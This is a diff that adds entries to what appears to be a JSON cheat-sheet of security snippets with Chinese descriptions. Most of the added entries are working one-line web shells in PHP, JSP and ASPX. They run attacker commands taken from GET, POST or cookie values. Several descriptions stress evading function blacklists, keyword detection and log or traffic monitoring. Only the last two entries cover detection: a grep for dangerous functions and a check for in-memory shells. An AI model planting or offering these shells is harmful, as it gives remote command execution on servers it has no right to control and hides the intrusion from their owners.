@@ -180,6 +180,169 @@
       "vars": [],
       "risk": "low",
       "source": "通用应急响应实践"
+    },
+    {
+      "id": "webshell-php-get",
+      "title": "GET 参数命令回显",
+      "category": "PHP",
+      "code": "<?php echo shell_exec($_GET['c']); ?>",
+      "desc": "用 shell_exec 读取命令输出，适合需要回显的场景，参数走 GET 便于直接访问。",
+      "tags": [
+        "webshell",
+        "php",
+        "rce"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "webshell-php-system",
+      "title": "system 直接回显",
+      "category": "PHP",
+      "code": "<?php system($_GET['c']); ?>",
+      "desc": "system 直接把命令输出写到响应，体积最小，检测关键字也最明显。",
+      "tags": [
+        "webshell",
+        "php",
+        "rce"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "webshell-php-two-param",
+      "title": "双参数动态调用",
+      "category": "PHP",
+      "code": "<?php $_GET['a']($_GET['b']); ?>",
+      "desc": "函数名与参数都由请求控制，便于现场切换执行方式，绕过固定函数黑名单。",
+      "tags": [
+        "webshell",
+        "php",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "webshell-php-create-function",
+      "title": "create_function 构造执行",
+      "category": "PHP",
+      "code": "<?php $x=create_function('',$_POST['c']);$x();?>",
+      "desc": "用 create_function 动态生成匿名函数，注意该函数在 PHP 8 已移除。",
+      "tags": [
+        "webshell",
+        "php",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "webshell-php-preg-e",
+      "title": "preg_replace /e 执行",
+      "category": "PHP",
+      "code": "<?php preg_replace('/.*/e',$_POST['c'],'');?>",
+      "desc": "利用 preg_replace 的 /e 修饰符执行替换结果，仅 PHP 7 之前可用。",
+      "tags": [
+        "webshell",
+        "php",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "webshell-php-include",
+      "title": "包含执行任意文件",
+      "category": "PHP",
+      "code": "<?php include($_GET['f']);?>",
+      "desc": "用 include 执行本地文件或远程地址，远程包含需 allow_url_include 开启。",
+      "tags": [
+        "webshell",
+        "php",
+        "include"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "webshell-php-cookie",
+      "title": "Cookie 传参马",
+      "category": "PHP",
+      "code": "<?php @eval($_COOKIE['cmd']); ?>",
+      "desc": "通过 Cookie 传参，减少请求体中的关键字暴露，便于规避日志与流量检测。",
+      "tags": [
+        "webshell",
+        "php",
+        "cookie"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "webshell-jsp-reflection",
+      "title": "JSP 反射调用 Runtime",
+      "category": "JSP",
+      "code": "<%=Class.forName(\"java.lang.Runtime\").getMethod(\"getRuntime\").invoke(null).exec(request.getParameter(\"cmd\"))%>",
+      "desc": "用反射绕过直接写 Runtime.getRuntime 的关键字检测，JDK 高版本仍可用。",
+      "tags": [
+        "webshell",
+        "jsp",
+        "reflection"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "webshell-aspx-eval",
+      "title": "ASPX eval 执行",
+      "category": "ASPX",
+      "code": "<%eval(Request.Item[\"cmd\"])%>",
+      "desc": "ASP 的 eval 直接执行表达式，体积小，需确认目标使用 VBScript 引擎。",
+      "tags": [
+        "webshell",
+        "asp"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "webshell-detect-grep",
+      "title": "危险函数关键字排查",
+      "category": "检测与加固",
+      "code": "grep -rEn \"eval\\(|assert\\(|base64_decode\\(\" /var/www",
+      "desc": "按危险函数关键字批量定位可疑文件，再人工确认是否为一句话木马。",
+      "tags": [
+        "webshell",
+        "detect"
+      ],
+      "vars": [],
+      "risk": "safe",
+      "source": "公开资料"
+    },
+    {
+      "id": "webshell-detect-memshell",
+      "title": "内存马基线比对",
+      "category": "内存马思路",
+      "code": "排查 Filter/Servlet/Listener 动态注册，对比启动时的类数量与字节码来源",
+      "desc": "内存马不落盘，需从 JVM 层比对已加载类与正常基线，重点看运行期新增的组件。",
+      "tags": [
+        "webshell",
+        "memshell",
+        "detect"
+      ],
+      "vars": [],
+      "risk": "safe",
+      "source": "公开资料"
     }
   ]
 }
